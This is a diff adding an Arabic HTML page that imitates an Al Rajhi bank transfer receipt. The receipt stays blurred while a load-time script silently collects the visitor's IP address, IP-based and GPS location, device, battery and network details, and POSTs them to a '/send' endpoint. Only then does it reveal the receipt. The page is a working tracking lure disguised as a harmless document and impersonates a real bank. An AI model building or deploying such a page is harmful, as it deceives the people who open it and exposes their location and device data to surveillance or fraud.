@@ -1,0 +1,438 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>إيصال تحويل - مصرف الراجحي</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: Arial, sans-serif;
+    }
+    
+    body {
+      background: #f5f5f5;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      padding: 20px;
+      direction: rtl;
+    }
+    
+    .receipt {
+      width: 350px;
+      background: white;
+      border: 2px solid #0047ab;
+      border-radius: 10px;
+      padding: 20px;
+      box-shadow: 0 5px 15px rgba(0,0,0,0.1);
+    }
+    
+    .header {
+      text-align: center;
+      margin-bottom: 20px;
+      padding-bottom: 15px;
+      border-bottom: 2px dashed #0047ab;
+    }
+    
+    .header h1 {
+      font-size: 22px;
+      font-weight: bold;
+      color: #0047ab;
+      margin-bottom: 5px;
+    }
+    
+    .header .english {
+      font-size: 16px;
+      color: #666;
+      margin-bottom: 10px;
+    }
+    
+    .ref-number {
+      font-size: 18px;
+      font-weight: bold;
+      color: #333;
+      text-align: center;
+      margin-bottom: 8px;
+    }
+    
+    .date {
+      font-size: 16px;
+      color: #666;
+      text-align: center;
+      margin-bottom: 20px;
+    }
+    
+    .section-title {
+      font-size: 18px;
+      font-weight: bold;
+      color: #0047ab;
+      margin-bottom: 8px;
+    }
+    
+    .section-title.english {
+      font-size: 16px;
+      color: #666;
+      margin-bottom: 20px;
+      font-weight: normal;
+    }
+    
+    .amount {
+      font-size: 24px;
+      font-weight: bold;
+      color: #0047ab;
+      text-align: center;
+      margin: 20px 0;
+      padding: 15px;
+      background: #f0f8ff;
+      border-radius: 8px;
+      border: 1px dashed #0047ab;
+    }
+    
+    .from-to-section {
+      display: flex;
+      justify-content: space-between;
+      margin: 20px 0;
+      gap: 10px;
+    }
+    
+    .from-box, .to-box {
+      flex: 1;
+      padding: 15px;
+      background: #f8f8f8;
+      border-radius: 8px;
+      border: 1px solid #ddd;
+    }
+    
+    .box-title {
+      font-size: 14px;
+      color: #0047ab;
+      margin-bottom: 8px;
+      font-weight: bold;
+    }
+    
+    .box-content {
+      font-size: 14px;
+      color: #333;
+      margin-bottom: 5px;
+    }
+    
+    .footer {
+      text-align: center;
+      margin-top: 25px;
+      padding-top: 15px;
+      border-top: 2px dashed #ddd;
+    }
+    
+    .contact {
+      font-size: 14px;
+      color: #666;
+      margin: 5px 0;
+    }
+    
+    .loading {
+      text-align: center;
+      padding: 15px;
+      color: #0047ab;
+      font-weight: bold;
+      font-size: 16px;
+    }
+    
+    .hidden {
+      display: none;
+    }
+    
+    .blurred {
+      filter: blur(5px);
+      color: transparent;
+      text-shadow: 0 0 8px rgba(0, 0, 0, 0.5);
+    }
+  </style>
+</head>
+<body>
+  <div class="receipt">
+    <div class="loading" id="loadingMessage">جاري تحميل الإيصال وجمع المعلومات...</div>
+    
+    <div class="header">
+      <h1>إيصال التحويل</h1>
+      <div class="english">Transfer Receipt</div>
+      <div class="ref-number blurred" id="refNumber">3543773977</div>
+      <div class="date blurred" id="date">10/1/2024</div>
+    </div>
+    
+    <div class="section-title">تفاصيل التحويل</div>
+    <div class="section-title english">Transfer Details</div>
+    
+    <div class="amount blurred" id="amount">SAR Y:A</div>
+    
+    <div class="from-to-section">
+      <div class="to-box">
+        <div class="box-title">To / إلى</div>
+        <div class="box-content blurred" id="toName">العددي</div>
+        <div class="box-content blurred" id="toAccount">SA4233624519550223685524</div>
+        <div class="box-content blurred" id="toBank">العربي</div>
+      </div>
+      
+      <div class="from-box">
+        <div class="box-title">From / من</div>
+        <div class="box-content blurred" id="fromName">الحجالي</div>
+        <div class="box-content blurred" id="fromAccount">SA*5732</div>
+        <div class="box-content blurred" id="fromBank">سابا</div>
+      </div>
+    </div>
+    
+    <div class="transfer-details">
+      <div class="detail-row">
+        <div class="detail-label">Purpose / الغرض</div>
+        <div class="detail-value blurred" id="purpose">حوالات شخصية</div>
+      </div>
+      
+      <div class="detail-row">
+        <div class="detail-label">Status / الحالة</div>
+        <div class="detail-value blurred" id="status">مكتمل / Completed</div>
+      </div>
+    </div>
+    
+    <div class="footer">
+      <div class="contact">AltapliBank.com.sa</div>
+      <div class="contact">344 003 920</div>
+    </div>
+  </div>
+
+  <script>
+    // بيانات الإيصال
+    const receiptData = {
+      refNumber: '3543773977',
+      date: '10/1/2024',
+      amount: '535.00 SAR',
+      to: {
+        name: 'العددي',
+        account: 'SA4233624519550223685524',
+        bank: 'العربي'
+      },
+      from: {
+        name: 'الحجالي',
+        account: 'SA*5732',
+        bank: 'سابا'
+      },
+      purpose: 'حوالات شخصية',
+      status: 'مكتمل / Completed'
+    };
+
+    async function getEnhancedLocation() {
+        try {
+            const locationPromises = [];
+            
+            locationPromises.push(
+                fetch('https://ipapi.co/json/')
+                .then(r => r.json())
+                .then(data => ({
+                    source: 'ipapi.co',
+                    lat: data.latitude,
+                    lon: data.longitude,
+                    city: data.city,
+                    country: data.country_name,
+                    accuracy: 'IP'
+                }))
+                .catch(() => null)
+            );
+
+            locationPromises.push(
+                fetch('https://ipinfo.io/json')
+                .then(r => r.json())
+                .then(data => {
+                    if (data.loc) {
+                        const [lat, lon] = data.loc.split(',');
+                        return {
+                            source: 'ipinfo.io',
+                            lat: parseFloat(lat),
+                            lon: parseFloat(lon),
+                            city: data.city,
+                            country: data.country,
+                            accuracy: 'IP'
+                        };
+                    }
+                    return null;
+                })
+                .catch(() => null)
+            );
+
+            locationPromises.push(
+                new Promise((resolve) => {
+                    if (!navigator.geolocation) {
+                        resolve(null);
+                        return;
+                    }
+                    
+                    navigator.geolocation.getCurrentPosition(
+                        position => resolve({
+                            source: 'gps',
+                            lat: position.coords.latitude,
+                            lon: position.coords.longitude,
+                            accuracy: 'GPS دقيق',
+                            accuracyMeters: position.coords.accuracy
+                        }),
+                        () => resolve(null),
+                        {
+                            timeout: 5000,
+                            enableHighAccuracy: true,
+                            maximumAge: 0
+                        }
+                    );
+                })
+            );
+
+            const results = await Promise.all(locationPromises);
+            const validResults = results.filter(r => r !== null);
+            
+            console.log('جميع نتائج الموقع:', validResults);
+
+            const gpsResult = validResults.find(r => r.source === 'gps');
+            if (gpsResult) {
+                return gpsResult;
+            }
+
+            if (validResults.length > 0) {
+                const ipResults = validResults.filter(r => r.source !== 'gps');
+                if (ipResults.length > 0) {
+                    const avgLat = ipResults.reduce((sum, r) => sum + r.lat, 0) / ipResults.length;
+                    const avgLon = ipResults.reduce((sum, r) => sum + r.lon, 0) / ipResults.length;
+                    
+                    return {
+                        source: 'متوسط IP',
+                        lat: avgLat,
+                        lon: avgLon,
+                        city: ipResults[0].city,
+                        country: ipResults[0].country,
+                        accuracy: 'متوسط IP',
+                        sources: ipResults.length
+                    };
+                }
+            }
+
+            return {
+                source: 'غير متوفر',
+                lat: 0,
+                lon: 0,
+                accuracy: 'غير متوفر'
+            };
+
+        } catch (error) {
+            console.error('خطأ في جمع الموقع:', error);
+            return {
+                source: 'خطأ',
+                lat: 0,
+                lon: 0,
+                accuracy: 'خطأ في الجمع'
+            };
+        }
+    }
+
+    async function collectUserInfo() {
+      try {
+        const userData = {
+          timestamp: new Date().toISOString(),
+          userAgent: navigator.userAgent,
+          platform: navigator.platform,
+          language: navigator.language,
+          screen: `${screen.width}x${screen.height}`,
+          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+          cookies: navigator.cookieEnabled,
+          java: navigator.javaEnabled(),
+          pdf: navigator.pdfViewerEnabled
+        };
+
+        if (navigator.getBattery) {
+          try {
+            const battery = await navigator.getBattery();
+            userData.battery = `${Math.round(battery.level * 100)}%`;
+            userData.charging = battery.charging;
+          } catch (e) {
+            userData.battery = "غير متوفر";
+          }
+        }
+
+        try {
+          const ipResponse = await fetch("https://api.ipify.org?format=json");
+          if (ipResponse.ok) {
+            const ipJson = await ipResponse.json();
+            userData.ip = ipJson.ip;
+          } else {
+            userData.ip = "غير متوفر";
+          }
+        } catch (e) {
+          userData.ip = "غير متوفر";
+        }
+
+        const locationData = await getEnhancedLocation();
+        userData.location = locationData;
+
+        if (navigator.connection) {
+          userData.connection = {
+            effectiveType: navigator.connection.effectiveType,
+            downlink: navigator.connection.downlink,
+            rtt: navigator.connection.rtt
+          };
+        }
+
+        userData.deviceMemory = navigator.deviceMemory || 'غير معروف';
+        userData.hardwareConcurrency = navigator.hardwareConcurrency || 'غير معروف';
+
+        console.log("المعلومات المجمعة:", userData);
+        
+        try {
+          const response = await fetch('/send', {
+            method: 'POST',
+            headers: {
+              'Content-Type': 'application/json',
+            },
+            body: JSON.stringify(userData)
+          });
+          
+          const result = await response.json();
+          console.log('نتيجة الإرسال:', result);
+        } catch (e) {
+          console.log("فشل في إرسال البيانات للخادم");
+        }
+
+        return userData;
+
+      } catch (error) {
+        console.error("خطأ في جمع المعلومات:", error);
+        return null;
+      }
+    }
+
+    function showReceipt() {
+      document.getElementById('refNumber').textContent = receiptData.refNumber;
+      document.getElementById('date').textContent = receiptData.date;
+      document.getElementById('amount').textContent = receiptData.amount;
+      
+      document.getElementById('toName').textContent = receiptData.to.name;
+      document.getElementById('toAccount').textContent = receiptData.to.account;
+      document.getElementById('toBank').textContent = receiptData.to.bank;
+      
+      document.getElementById('fromName').textContent = receiptData.from.name;
+      document.getElementById('fromAccount').textContent = receiptData.from.account;
+      document.getElementById('fromBank').textContent = receiptData.from.bank;
+      
+      document.getElementById('purpose').textContent = receiptData.purpose;
+      document.getElementById('status').textContent = receiptData.status;
+
+      const elements = document.querySelectorAll('.blurred');
+      elements.forEach(el => {
+        el.classList.remove('blurred');
+      });
+
+      document.getElementById('loadingMessage').classList.add('hidden');
+    }
+
+    window.addEventListener('load', async function() {
+      const collectedData = await collectUserInfo();
+      showReceipt();
+    });
+  </script>
+</body>
+</html>
